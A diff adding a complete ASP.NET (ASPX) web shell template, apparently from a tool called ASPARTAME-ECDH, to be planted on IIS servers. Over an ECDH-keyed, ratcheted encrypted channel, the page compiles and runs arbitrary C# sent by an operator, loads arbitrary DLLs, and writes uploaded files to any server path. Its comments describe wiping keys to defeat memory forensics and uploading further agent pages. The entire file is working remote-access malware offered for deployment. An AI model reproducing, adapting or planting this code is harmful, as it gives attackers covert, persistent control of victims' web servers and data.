@@ -1,0 +1,405 @@
+<%@ Page Language="C#" EnableSessionState="false" %>
+<%@ Import Namespace="System" %>
+<%@ Import Namespace="System.IO" %>
+<%@ Import Namespace="System.Text" %>
+<%@ Import Namespace="System.Web" %>
+<%@ Import Namespace="System.Collections.Generic" %>
+<%@ Import Namespace="System.Security.Cryptography" %>
+<%@ Import Namespace="System.Linq" %>
+<%@ Import Namespace="System.CodeDom.Compiler" %>
+<%@ Import Namespace="Microsoft.CSharp" %>
+<%@ Import Namespace="System.Reflection" %>
+<%@ Import Namespace="System.Runtime.InteropServices" %>
+<%@ Assembly Name="System.Core" %>
+<%@ Assembly Name="Microsoft.CSharp" %>
+<script runat="server">
+private const string HMAC_B64 = "{{HMAC_KEY_B64}}";
+private static readonly object SessionLock = new object();
+private static readonly Dictionary<string, SState> Sessions = new Dictionary<string, SState>();
+// Ratchet state: Key = K_i (current), Prev = K_(i-1) kept only for the single
+// lost-response window. Both are zeroed as soon as they are replaced or dropped,
+// so a process dump only ever exposes the current and previous command keys.
+private sealed class SState { public byte[] Key; public byte[] Prev; public bool PrevUsed; public DateTime LastSeen; public int Uses; public readonly object Mu = new object(); public readonly HashSet<string> Nonces = new HashSet<string>(); }
+// U2 raw upload channel: chunks are POSTed to ?u=<token> as plain
+// AES-CBC + HMAC-SHA256 (no home-grown GCM, no base64 wrapper), so the
+// shell CPU cost is orders of magnitude lower than U1 frames.
+private static readonly Dictionary<string, UState> Uploads = new Dictionary<string, UState>();
+private sealed class UState { public byte[] Key; public byte[] Mac; public string Path; public long Size; public long Total; public DateTime LastSeen; public FileStream Fs; public bool Random; }
+// U4 random-offset direct write: NTFS zero-fills the gap synchronously when a
+// write extends past EOF, so lanes starting at 28/57/.../199MB would zero-fill
+// ~200MB. Registration marks the file sparse and SetLength(total); later seeks
+// allocate only real data blocks.
+[DllImport("kernel32.dll", SetLastError = true)]
+private static extern bool DeviceIoControl(IntPtr h, uint code, IntPtr inBuf, uint inSize, IntPtr outBuf, uint outSize, out uint ret, IntPtr ov);
+private const uint FSCTL_SET_SPARSE = 0x000900C4;
+private static FileStream OpenRandom(string path, long total) {
+    var fs = new FileStream(path, FileMode.OpenOrCreate, FileAccess.ReadWrite, FileShare.ReadWrite | FileShare.Delete);
+    try { uint ret; DeviceIoControl(fs.SafeFileHandle.DangerousGetHandle(), FSCTL_SET_SPARSE, IntPtr.Zero, 0, IntPtr.Zero, 0, out ret, IntPtr.Zero); } catch {}
+    long want = Math.Max(total, fs.Length);
+    if (want > 0 && fs.Length != want) fs.SetLength(want);
+    return fs;
+}
+// UploadLock only guards the Uploads table and Size counters: bulk disk writes
+// must stay outside it, or parallel uploads serialize on slow disks/AV scans
+// (5s per chunk x 4 queued = 20s, also stalling ECDH nonce bookkeeping).
+// Chunks of one token are sent serially by the client anyway.
+private static readonly object UploadLock = new object();
+private static long u4size(string p) { try { var fi = new FileInfo(p); return fi.Exists ? fi.Length : 0; } catch { return 0; } }
+private static string CleanB64(string s, string stage) {
+    if (s == null) throw new FormatException("stage=" + stage + " null input");
+    StringBuilder b = new StringBuilder(s.Length);
+    for (int i = 0; i < s.Length; i++) {
+        char c = s[i];
+        // Proxies or IIS chunked text may append CR/LF to the HTTP body. Trim only
+        // transport whitespace; still fail fast on control/URL/base64 garbage chars.
+        if (c == ' ' || c == '\t' || c == '\r' || c == '\n') continue;
+        bool valid = (c >= 'A' && c <= 'Z') || (c >= 'a' && c <= 'z')
+            || (c >= '0' && c <= '9') || c == '+' || c == '/' || c == '=';
+        if (!valid) throw new FormatException("stage=" + stage + " invalid char at " + i + " code=" + ((int)c));
+        b.Append(c);
+    }
+    if (b.Length == 0 || (b.Length & 3) != 0)
+        throw new FormatException("stage=" + stage + " invalid length=" + b.Length);
+    try { return b.ToString(); } catch (Exception ex) { throw new FormatException("stage=" + stage + " " + ex.Message); }
+}
+private static byte[] B64(string s) { return Convert.FromBase64String(s == null ? null : CleanB64(s, "B64")); }
+private static string B64(byte[] b) { return Convert.ToBase64String(b); }
+private static byte[] Hex(string s) { byte[] b = new byte[s.Length / 2]; for (int i = 0; i < b.Length; i++) b[i] = Convert.ToByte(s.Substring(i * 2, 2), 16); return b; }
+private static string Hex(byte[] b) { StringBuilder s = new StringBuilder(b.Length * 2); foreach (byte x in b) s.Append(x.ToString("x2")); return s.ToString(); }
+private static byte[] HM(byte[] key, byte[] data) { using (HMACSHA256 h = new HMACSHA256(key)) return h.ComputeHash(data); }
+private static byte[] HK(byte[] ikm, byte[] salt, string info, int len) {
+    byte[] prk; using (HMACSHA256 p = new HMACSHA256(salt)) prk = p.ComputeHash(ikm);
+    byte[] outv = new byte[len], t = new byte[0], ib = Encoding.UTF8.GetBytes(info); int pos = 0;
+    for (int n = 1; pos < len; n++) { byte[] input = Cat(t, ib, new byte[] { (byte)n }); using (HMACSHA256 h = new HMACSHA256(prk)) t = h.ComputeHash(input); int c = Math.Min(t.Length, len - pos); System.Buffer.BlockCopy(t, 0, outv, pos, c); pos += c; }
+    return outv;
+}
+private static byte[] Cat(params byte[][] a) { int n = 0; foreach (byte[] x in a) n += x.Length; byte[] r = new byte[n]; int p = 0; foreach (byte[] x in a) { System.Buffer.BlockCopy(x, 0, r, p, x.Length); p += x.Length; } return r; }
+private static byte[] Random(int n) { byte[] b = new byte[n]; using (RandomNumberGenerator r = RandomNumberGenerator.Create()) r.GetBytes(b); return b; }
+private static bool Eq(byte[] a, byte[] b) { if (a == null || b == null || a.Length != b.Length) return false; int x = 0; for (int i = 0; i < a.Length; i++) x |= a[i] ^ b[i]; return x == 0; }
+private static void Status(int code) { HttpContext.Current.Response.StatusCode = code; }
+private static void Emit(byte[] frame) { HttpContext r = HttpContext.Current; r.Response.Clear(); r.Response.StatusCode = 200; r.Response.ContentType = "application/octet-stream"; r.Response.Headers["Cache-Control"] = "no-store"; r.Response.Write(B64(frame)); r.Response.Flush(); }
+{{ECDH_DATAPLANE}}
+private static byte[] Pub(ECDiffieHellmanCng e) { byte[] b = e.Key.Export(CngKeyBlobFormat.EccPublicBlob), raw = new byte[65]; raw[0] = 4; System.Buffer.BlockCopy(b, 8, raw, 1, 64); return raw; }
+private static CngKey Import(byte[] raw) { if (raw.Length != 65 || raw[0] != 4) throw new CryptographicException(); byte[] b = new byte[8 + 64]; b[0] = 0x45; b[1] = 0x43; b[2] = 0x4B; b[3] = 0x31; b[4] = 32; System.Buffer.BlockCopy(raw, 1, b, 8, 64); return CngKey.Import(b, CngKeyBlobFormat.EccPublicBlob); }
+private static byte[] HmacKey;
+private static void Wipe(byte[] b) { if (b != null) Array.Clear(b, 0, b.Length); }
+private static void WipeSession(SState s) { if (s == null) return; Wipe(s.Key); Wipe(s.Prev); }
+private static void WipeU(UState u) { if (u == null) return; Wipe(u.Key); Wipe(u.Mac); }
+// SweepSessions lazily expires idle sessions on every request (no background timers
+// in a page shell) and zeroes the keys instead of just dropping the dictionary entry.
+private static void SweepSessions() {
+    List<SState> dead = null;
+    lock (SessionLock) {
+        List<string> gone = null;
+        foreach (var kv in Sessions) {
+            if ((DateTime.UtcNow - kv.Value.LastSeen).TotalSeconds > 300) { if (gone == null) gone = new List<string>(); gone.Add(kv.Key); }
+        }
+        if (gone != null) { dead = new List<SState>(); foreach (string g in gone) { SState st; if (Sessions.TryGetValue(g, out st)) { dead.Add(st); Sessions.Remove(g); } } }
+    }
+    if (dead != null) foreach (SState st in dead) { lock (st.Mu) { WipeSession(st); } }
+}
+private static SState Get(string sid) {
+    SState s; bool expired;
+    lock (SessionLock) {
+        if (!Sessions.TryGetValue(sid, out s)) return null;
+        expired = (DateTime.UtcNow - s.LastSeen).TotalSeconds > 300;
+        if (expired) Sessions.Remove(sid);
+    }
+    if (!expired) return s;
+    lock (s.Mu) { WipeSession(s); }
+    return null;
+}
+// BulkReceive handles one U2 chunk: body = IV(16) + plainLen(4, BE) + AES-CBC(PKCS7) + HMAC-SHA256(0..20+ctLen).
+private static void BulkReceive(string tok) {
+    HttpContext cx = HttpContext.Current;
+    UState u;
+    long curSize;
+    lock (UploadLock) {
+        if (!Uploads.TryGetValue(tok, out u)) { Status(404); return; }
+        double idleSec = (DateTime.UtcNow - u.LastSeen).TotalSeconds;
+        if (idleSec > 3600) {
+            if (u.Fs != null) { try { u.Fs.Dispose(); } catch {} }
+            Uploads.Remove(tok); WipeU(u); Status(404); return;
+        }
+        // Close streams idle >2min: release handles and let AV/merge finish cleanly.
+        if (u.Fs != null && idleSec > 120) { try { u.Fs.Dispose(); } catch {} u.Fs = null; }
+        curSize = u.Size;
+        u.LastSeen = DateTime.UtcNow;
+    }
+    int len = cx.Request.ContentLength;
+    if (len < 52 || len > (8 << 20)) { Status(400); return; }
+    byte[] buf = new byte[len]; int got = 0;
+    while (got < len) { int n = cx.Request.InputStream.Read(buf, got, len - got); if (n <= 0) break; got += n; }
+    if (got != len) { Status(400); return; }
+    int ctLen = len - 52;
+    if ((ctLen & 15) != 0) { Status(400); return; }
+    long off = -1;
+    string os = cx.Request.QueryString["o"];
+    if (!string.IsNullOrEmpty(os)) { long tv; if (long.TryParse(os, out tv)) off = tv; }
+    // Sequential mode (U2) requires offset == current size; random mode (U4) seeks
+    // to the absolute offset so clients write one file in parallel (no part+merge 3x IO).
+    if (!u.Random && off >= 0 && off != curSize) {
+        cx.Response.Clear(); cx.Response.StatusCode = 200; cx.Response.ContentType = "text/plain";
+        cx.Response.Write("ERR_OFF:" + curSize);
+        cx.Response.Flush();
+        return;
+    }
+    int plainLen = (buf[16] << 24) | (buf[17] << 16) | (buf[18] << 8) | buf[19];
+    byte[] tag; using (HMACSHA256 hm = new HMACSHA256(u.Mac)) tag = hm.ComputeHash(buf, 0, 20 + ctLen);
+    int diff = 0; for (int i = 0; i < 32; i++) diff |= tag[i] ^ buf[20 + ctLen + i];
+    if (diff != 0) { Status(403); return; }
+    byte[] iv = new byte[16]; System.Buffer.BlockCopy(buf, 0, iv, 0, 16);
+    byte[] plain;
+    using (Aes aes = Aes.Create()) {
+        aes.Key = u.Key; aes.Mode = CipherMode.CBC; aes.Padding = PaddingMode.PKCS7;
+        using (ICryptoTransform dec = aes.CreateDecryptor(u.Key, iv)) plain = dec.TransformFinalBlock(buf, 20, ctLen);
+    }
+    if (plainLen < 0 || plainLen > plain.Length) { Status(400); return; }
+    // Reuse UState.Fs: one FileStream per part, appended across chunks. Opening and
+    // closing per chunk made Windows AV-scan/metadata-flush each time (228MB meant
+    // 228 close-scans; a chunk degraded from 95ms to 35s). Share modes allow
+    // Read/Write/Delete so merge/cleanup can proceed while the stream stays open.
+    long newSize;
+    lock (u) {
+        if (u.Random) {
+            if (u.Fs == null) {
+                u.Fs = OpenRandom(u.Path, u.Total);
+            }
+            long pos = off >= 0 ? off : u.Size;
+            try {
+                u.Fs.Seek(pos, SeekOrigin.Begin);
+                u.Fs.Write(plain, 0, plainLen);
+                u.Fs.Flush();
+            } catch {
+                try { u.Fs.Dispose(); } catch {}
+                u.Fs = null;
+                throw;
+            }
+            if (pos + plainLen > u.Size) u.Size = pos + plainLen;
+            newSize = u.Size;
+            u.LastSeen = DateTime.UtcNow;
+        } else {
+            if (off >= 0 && off != u.Size) {
+                cx.Response.Clear(); cx.Response.StatusCode = 200; cx.Response.ContentType = "text/plain";
+                cx.Response.Write("ERR_OFF:" + u.Size);
+                cx.Response.Flush();
+                return;
+            }
+            if (u.Fs == null) {
+                FileMode fm2 = u.Size == 0 ? FileMode.Create : FileMode.Append;
+                u.Fs = new FileStream(u.Path, fm2, FileAccess.Write, FileShare.ReadWrite | FileShare.Delete);
+            }
+            try {
+                u.Fs.Write(plain, 0, plainLen);
+                u.Fs.Flush();
+            } catch {
+                try { u.Fs.Dispose(); } catch {}
+                u.Fs = null;
+                throw;
+            }
+            newSize = u.Fs.Length;
+            u.Size = newSize;
+            u.LastSeen = DateTime.UtcNow;
+        }
+    }
+    cx.Response.Clear(); cx.Response.StatusCode = 200; cx.Response.ContentType = "text/plain";
+    cx.Response.Write("OK\t" + newSize);
+    cx.Response.Flush();
+}
+// Compile cache: compile each command's C# source only once.
+// CSharpCodeProvider costs 200ms~2s per compile (worse on 2-core IIS) and burns a
+// worker thread; every dir/attr refresh during uploads recompiled and starved the
+// thread pool, freezing the UI during large transfers. Key = SHA256(src), max 64, FIFO.
+private static readonly object CompileLock = new object();
+private static readonly Dictionary<string, Assembly> Compiled = new Dictionary<string, Assembly>();
+private static readonly Queue<string> CompiledOrder = new Queue<string>();
+private const int CompiledMax = 64;
+private static Assembly CompileCached(string src) {
+    byte[] hb; using (SHA256 sha = SHA256.Create()) hb = sha.ComputeHash(Encoding.UTF8.GetBytes(src));
+    string key = Hex(hb);
+    lock (CompileLock) { Assembly hit; if (Compiled.TryGetValue(key, out hit)) return hit; }
+    CSharpCodeProvider cp = new CSharpCodeProvider(); CompilerParameters par = new CompilerParameters(); par.GenerateInMemory = true; par.ReferencedAssemblies.Add("System.dll"); par.ReferencedAssemblies.Add("System.Data.dll"); par.ReferencedAssemblies.Add("System.Core.dll"); par.ReferencedAssemblies.Add("System.Web.dll"); par.ReferencedAssemblies.Add("Microsoft.CSharp.dll");
+    CompilerResults r = cp.CompileAssemblyFromSource(par, src); if (r.Errors.HasErrors) { string errs = ""; foreach (System.CodeDom.Compiler.CompilerError ce in r.Errors) errs += ce.ToString() + ";"; throw new Exception(errs); }
+    Assembly asm = r.CompiledAssembly;
+    lock (CompileLock) {
+        if (!Compiled.ContainsKey(key)) {
+            if (Compiled.Count >= CompiledMax) { while (CompiledOrder.Count > 0) { string old = CompiledOrder.Dequeue(); if (Compiled.Remove(old)) break; } }
+            Compiled[key] = asm; CompiledOrder.Enqueue(key);
+        }
+    }
+    return asm;
+}
+private static string Execute(byte[] encodedSource) {
+    byte[] payload = Convert.FromBase64String(CleanB64(Encoding.UTF8.GetString(encodedSource), "ASPX_SOURCE"));
+    // U3 close frame: 'U','3' + token(32) -- flush, close the upload stream, unregister.
+    // Handles must be released promptly: otherwise ASP.NET cannot compile a freshly
+    // uploaded agent page ("file in use by another process", write handle still open).
+    if (payload.Length >= 34 && payload[0] == (byte)'U' && payload[1] == (byte)'3') {
+        string ctok = Encoding.ASCII.GetString(payload, 2, 32);
+        long csize = 0;
+        lock (UploadLock) {
+            UState cu;
+            if (Uploads.TryGetValue(ctok, out cu)) {
+                lock (cu) { if (cu.Fs != null) { try { cu.Fs.Flush(); cu.Fs.Dispose(); } catch {} cu.Fs = null; } csize = cu.Size; }
+                Uploads.Remove(ctok);
+                WipeU(cu);
+            }
+        }
+        return "OK\t" + csize;
+    }
+    if (payload.Length >= 99 && payload[0] == (byte)'U' && (payload[1] == (byte)'2' || payload[1] == (byte)'4')) {
+        bool randomMode = payload[1] == (byte)'4';
+        int pathOff = 98;
+        long totalWanted = 0;
+        if (randomMode) {
+            // U4 layout: token(32)+ek(32)+mk(32)+total(8,BE)+path+0
+            if (payload.Length < 107) throw new Exception("bad upload reg");
+            for (int k = 0; k < 8; k++) totalWanted = (totalWanted << 8) | payload[98 + k];
+            pathOff = 106;
+        }
+        int nulr = Array.IndexOf(payload, (byte)0, pathOff);
+        if (nulr < pathOff) throw new Exception("bad upload reg");
+        string tok = Encoding.ASCII.GetString(payload, 2, 32);
+        byte[] ek = new byte[32]; System.Buffer.BlockCopy(payload, 34, ek, 0, 32);
+        byte[] mk = new byte[32]; System.Buffer.BlockCopy(payload, 66, mk, 0, 32);
+        string upath2 = Encoding.UTF8.GetString(payload, pathOff, nulr - pathOff);
+        lock (UploadLock) {
+            UState prev; if (Uploads.TryGetValue(tok, out prev)) { if (prev.Fs != null) { try { prev.Fs.Dispose(); } catch {} prev.Fs = null; } Uploads.Remove(tok); WipeU(prev); }
+            if (Uploads.Count >= 16) { string oldk = null; DateTime ots = DateTime.MaxValue; foreach (var kv in Uploads) { if (kv.Value.LastSeen < ots) { ots = kv.Value.LastSeen; oldk = kv.Key; } } if (oldk != null) { UState ev; if (Uploads.TryGetValue(oldk, out ev) && ev.Fs != null) { try { ev.Fs.Dispose(); } catch {} } Uploads.Remove(oldk); WipeU(ev); } }
+            Uploads[tok] = new UState { Key = ek, Mac = mk, Path = upath2, Size = randomMode ? u4size(upath2) : 0,
+                Total = totalWanted, LastSeen = DateTime.UtcNow, Random = randomMode };
+            if (randomMode) {
+                UState su = Uploads[tok];
+                try { if (su.Fs != null) { try { su.Fs.Dispose(); } catch {} } su.Fs = OpenRandom(upath2, totalWanted); }
+                catch { su.Fs = null; }
+            }
+        }
+        return "OK";
+    }
+    if (payload.Length >= 5 && payload[0] == (byte)'U' && payload[1] == (byte)'1') {
+        int nul = Array.IndexOf(payload, (byte)0, 3);
+        if (nul < 0) throw new Exception("bad upload frame");
+        string upath = Encoding.UTF8.GetString(payload, 3, nul - 3);
+        FileMode fm = payload[2] == (byte)'A' ? FileMode.Append : FileMode.Create;
+        using (var ufs = new FileStream(upath, fm, FileAccess.Write)) { ufs.Write(payload, nul + 1, payload.Length - nul - 1); }
+        return "OK\t" + new FileInfo(upath).Length;
+    }
+    if (payload.Length > 65 && payload[0] == (byte)'C') {
+        string h = Encoding.ASCII.GetString(payload, 1, 64);
+        string pstr = Encoding.UTF8.GetString(payload, 65, payload.Length - 65);
+        Assembly asm; lock (CompileLock) { if (!Compiled.TryGetValue("AE:" + h, out asm)) { return "ASPARTAME_NEED_DLL"; } }
+        Type ae = asm.GetType("Ae");
+        object inst = Activator.CreateInstance(ae, new object[]{ pstr, Path.GetDirectoryName(HttpContext.Current.Request.PhysicalPath), asm });
+        return Convert.ToString(ae.GetMethod("Run").Invoke(inst, null));
+    }
+    if (payload.Length > 8 && payload[0]==(byte)'A' && payload[1]==(byte)'S' && payload[2]==(byte)'E' && payload[3]==(byte)'X') {
+        int dl = ((payload[4]&255)<<24)|((payload[5]&255)<<16)|((payload[6]&255)<<8)|(payload[7]&255);
+        byte[] dll = new byte[dl]; System.Buffer.BlockCopy(payload, 8, dll, 0, dl);
+        string pstr = Encoding.UTF8.GetString(payload, 8 + dl, payload.Length - 8 - dl);
+        byte[] hb2; using (SHA256 sha2 = SHA256.Create()) hb2 = sha2.ComputeHash(dll);
+        string akey = "AE:" + Hex(hb2);
+        Assembly asm; lock (CompileLock) { if (!Compiled.TryGetValue(akey, out asm)) { asm = Assembly.Load(dll); Compiled[akey] = asm; } }
+        Type ae = asm.GetType("Ae");
+        object inst = Activator.CreateInstance(ae, new object[]{ pstr, Path.GetDirectoryName(HttpContext.Current.Request.PhysicalPath), asm });
+        return Convert.ToString(ae.GetMethod("Run").Invoke(inst, null));
+    }
+    string s = Encoding.UTF8.GetString(payload);
+    s = s.Replace("public static void run(HttpResponse r)", "public static string run()");
+    s = s.Replace("r.Write(", "__o.Write(").Replace("r.Flush()", "__o.Flush()").Replace("return;", "return __o.ToString();");
+    s = s.Replace("public static string run() {", "public static string run() { StringWriter __o = new StringWriter();");
+    int end = s.LastIndexOf("\n  }\n}");
+    if (end < 0) throw new Exception("bad source");
+    s = s.Substring(0, end) + "\n  return __o.ToString();" + s.Substring(end);
+    return Convert.ToString(CompileCached(s).GetType("R").GetMethod("run").Invoke(null, null));
+}
+protected void Page_Load(object sender, EventArgs e) {
+    try {
+        HmacKey = Convert.FromBase64String(CleanB64(HMAC_B64, "HMAC"));
+        SweepSessions();
+        if (Request.QueryString["aspdbg"] == "1") { Response.ContentType = "text/plain"; Response.Write("ASPARTAME-ECDH v2.6 ASPX\nSESSIONS=multi\nUPLOAD=raw1\nUPLOAD=raw2\nUPLOAD=raw3\nUPLOAD=raw4\nCIPHER={{CIPHER_MODE}}\nTOKEN=1"); return; }
+        string utok = Request.QueryString["u"];
+        if (!string.IsNullOrEmpty(utok)) { BulkReceive(utok); return; }
+        byte[] raw = new byte[Request.ContentLength]; int got = 0; while (got < raw.Length) { int n = Request.InputStream.Read(raw, got, raw.Length - got); if (n <= 0) break; got += n; } Array.Resize(ref raw, got);
+        byte[] body = Convert.FromBase64String(CleanB64(Encoding.UTF8.GetString(raw), "BODY")); if (body.Length < 2) { Status(400); return; }
+        string magic = Encoding.ASCII.GetString(body, 0, 2);
+        if (magic == "HS") {
+            if (body.Length != 67 || body[2] != 4) { Status(400); return; }
+            using (CngKey key = CngKey.Create(CngAlgorithm.ECDiffieHellmanP256)) using (ECDiffieHellmanCng srv = new ECDiffieHellmanCng(key)) { using (CngKey peer = Import(body.Skip(2).ToArray())) {
+                byte[] z = srv.DeriveKeyMaterial(peer); byte[] sidb = Random(16); string sid = Hex(sidb); byte[] k = HK(z, sidb, "aspartame-v2", 32); byte[] nonce = Random(12);
+                // "OK2" tells the client this shell ratchets: every C1 carries the next key.
+                byte[] ack = Seal(k, nonce, sidb, Encoding.UTF8.GetBytes("OK2"));
+                byte[] pub = Pub(srv);
+                byte[] frame = Cat(Encoding.ASCII.GetBytes("OK"), pub, Encoding.ASCII.GetBytes(sid), nonce, ack);
+                // Cap concurrent sessions at 8 (default lane + up to 4 upload lanes + slack)
+                // and zero evicted keys: a memory dump must never expose many past sessions.
+                SState ev = null;
+                lock (SessionLock) {
+                    if (Sessions.Count >= 8) {
+                        string oldest = null; DateTime ot = DateTime.MaxValue;
+                        foreach (var kv in Sessions) { if (kv.Value.LastSeen < ot) { ot = kv.Value.LastSeen; oldest = kv.Key; } }
+                        if (oldest != null) { Sessions.TryGetValue(oldest, out ev); Sessions.Remove(oldest); }
+                    }
+                    Sessions[sid] = new SState { Key = k, LastSeen = DateTime.UtcNow, Uses = 0 };
+                }
+                if (ev != null) { lock (ev.Mu) { WipeSession(ev); } }
+                Emit(frame); return;
+            } }
+        }
+        if (magic == "C0") {
+            if (body.Length < 46) { Status(400); return; }
+            string sid = Encoding.ASCII.GetString(body, 2, 32);
+            SState s = Get(sid); if (s == null) { Status(440); return; }
+            byte[] nonce = body.Skip(34).Take(12).ToArray();
+            string nh = Hex(nonce);
+            byte[] aad = Hex(sid);
+            byte[] ct = body.Skip(46).ToArray();
+            lock (s.Mu) {
+                if (s.Nonces.Contains(nh)) { Status(409); return; }
+                s.Nonces.Add(nh);
+                if (s.Nonces.Count > 128) { string first = null; foreach (string x in s.Nonces) { first = x; break; } s.Nonces.Remove(first); }
+                // Ratchet: try the current key first, then the previous one exactly once
+                // (lost-response window). Everything older was already zeroed.
+                byte[] usedKey = s.Key; bool usedPrev = false; byte[] plain = null;
+                if (usedKey != null) { try { plain = Open(usedKey, nonce, aad, ct); } catch { plain = null; } }
+                if (plain == null && s.Prev != null && !s.PrevUsed) {
+                    try { plain = Open(s.Prev, nonce, aad, ct); } catch { plain = null; }
+                    if (plain != null) { usedPrev = true; usedKey = s.Prev; }
+                }
+                if (plain == null) { Status(400); return; }
+                string output; try { output = Execute(plain); } catch (Exception ex) { output = "ERROR:" + ex.Message; }
+                byte[] outb = Encoding.UTF8.GetBytes(output);
+                byte[] nextKey;
+                if (usedPrev) {
+                    // Client never saw the previous response: keep the chain, return the
+                    // current key so both sides re-sync.
+                    s.PrevUsed = true;
+                    nextKey = s.Key;
+                } else {
+                    nextKey = Random(32);
+                    Wipe(s.Prev);
+                    s.Prev = s.Key;
+                    s.PrevUsed = false;
+                    s.Key = nextKey;
+                }
+                s.Uses++;
+                s.LastSeen = DateTime.UtcNow;
+                bool drop = s.Uses >= 128;
+                byte[] n2 = Random(12);
+                // Client finishRatchet checks HMAC(shell_key, sid || n2 || nextKey).
+                byte[] tag = HM(HmacKey, Cat(aad, n2, nextKey));
+                byte[] c = Seal(usedKey, n2, aad, Cat(outb, tag, nextKey));
+                if (drop) { lock (SessionLock) { Sessions.Remove(sid); } }
+                Emit(Cat(Encoding.ASCII.GetBytes("C1"), n2, c));
+                if (drop) { WipeSession(s); }
+                return;
+            }
+        }
+        Status(404);
+    } catch (Exception ex) {
+        Response.Clear();
+        Response.StatusCode = 500;
+        Response.ContentType = "text/plain; charset=utf-8";
+        Response.Write("ASPX_ECDH_ERROR|" + ex.GetType().FullName + "|" + ex.Message);
+    }
+}
+</script>
